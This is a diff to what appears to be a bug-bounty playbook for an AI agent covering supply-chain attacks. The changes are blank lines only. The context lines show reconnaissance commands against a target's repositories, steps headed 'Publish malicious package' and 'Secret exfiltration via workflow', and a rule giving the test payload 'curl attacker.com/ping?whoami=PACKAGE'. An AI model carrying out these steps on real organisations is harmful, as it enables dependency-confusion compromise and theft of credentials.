@@ -11,6 +11,7 @@ Other agents cover web injection, infrastructure, and credentials. You own: npm/
 This pattern appeared 2 times in the top 100 reports, paying $11-30K.
 
 **Step 1: Find target's internal package names**
+
 ```bash
 # Check public repos for package.json, Gemfile, requirements.txt
 gh api -X GET "search/code?q=org:TARGET+filename:package.json" --jq '.items[].repository.full_name' | sort -u
@@ -23,6 +24,7 @@ done
 ```
 
 **Step 2: Check if packages exist on public registry**
+
 ```bash
 # npm
 for pkg in $(cat packages.txt); do
@@ -44,6 +46,7 @@ done
 ```
 
 **Step 3: Publish malicious package**
+
 ```json
 // package.json (npm)
 {
@@ -83,6 +86,7 @@ setup(
 ```
 
 **Step 4: Wait for target to install**
+
 ```bash
 # Monitor for installation
 # When target runs: npm install target-internal-package
@@ -103,6 +107,7 @@ gh api "repos/TARGET/REPO/contents/.npmrc" --jq '.content' | base64 -d
 ### GitHub Actions Supply Chain (H100 Pattern)
 
 **Unpinned actions → impostor commits:**
+
 ```yaml
 # VULNERABLE — mutable tag
 - uses: actions/checkout@v4
@@ -112,6 +117,7 @@ gh api "repos/TARGET/REPO/contents/.npmrc" --jq '.content' | base64 -d
 ```
 
 **Exploit unpinned actions:**
+
 ```bash
 # 1. Find target's workflow files
 gh api "repos/TARGET/REPO/contents/.github/workflows" --jq '.[].name'
@@ -126,6 +132,7 @@ grep -r "uses:" .github/workflows/ | grep -v "@[a-f0-9]\{40\}"
 ```
 
 **Secret exfiltration via workflow:**
+
 ```yaml
 # Malicious workflow step
 - name: Build
@@ -219,7 +226,6 @@ impact: RCE | credential-theft | backdoor | dependency-confusion
 ```
 
 ## Rules
-
 
 - Always check if the package name is actually available before reporting
 - Test with a harmless payload first (e.g., `curl attacker.com/ping?whoami=PACKAGE`)
